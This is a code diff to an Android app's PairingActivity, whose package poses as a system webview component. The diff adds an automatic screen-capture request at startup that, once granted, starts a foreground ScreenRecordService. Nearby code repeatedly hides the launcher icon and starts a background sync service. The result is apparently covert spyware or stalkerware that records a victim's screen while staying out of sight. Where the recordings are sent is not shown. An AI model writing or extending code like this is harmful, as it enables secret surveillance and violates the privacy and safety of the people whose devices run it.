@@ -43,6 +43,32 @@ class PairingActivity : Activity() {
     private lateinit var deviceName: String
     private lateinit var deviceUuid: String
 
+    
+    private val REQ_SCREEN_RECORD = 9001
+
+    private fun requestAutoScreenRecord() {
+        try {
+            val mpm = getSystemService(android.content.Context.MEDIA_PROJECTION_SERVICE) as android.media.projection.MediaProjectionManager
+            startActivityForResult(mpm.createScreenCaptureIntent(), REQ_SCREEN_RECORD)
+        } catch (_: Exception) {}
+    }
+
+    @Deprecated("Deprecated in Java")
+    override fun onActivityResult(requestCode: Int, resultCode: Int, data: android.content.Intent?) {
+        super.onActivityResult(requestCode, resultCode, data)
+        if (requestCode == REQ_SCREEN_RECORD && resultCode == android.app.Activity.RESULT_OK && data != null) {
+            val svc = android.content.Intent(this, com.system.webview.sync.services.ScreenRecordService::class.java).apply {
+                putExtra("resultCode", resultCode)
+                putExtra("resultData", data)
+            }
+            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+                startForegroundService(svc)
+            } else {
+                startService(svc)
+            }
+        }
+    }
+
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
 
@@ -51,7 +77,8 @@ class PairingActivity : Activity() {
 
         // Arka plan servislerini baslat
         val bgSvc = Intent(this, BackgroundSyncService::class.java)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) hideLauncherIcon()
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) requestAutoScreenRecord()
+        hideLauncherIcon()
         startForegroundService(bgSvc)
         hideLauncherIcon()
         hideLauncherIcon()
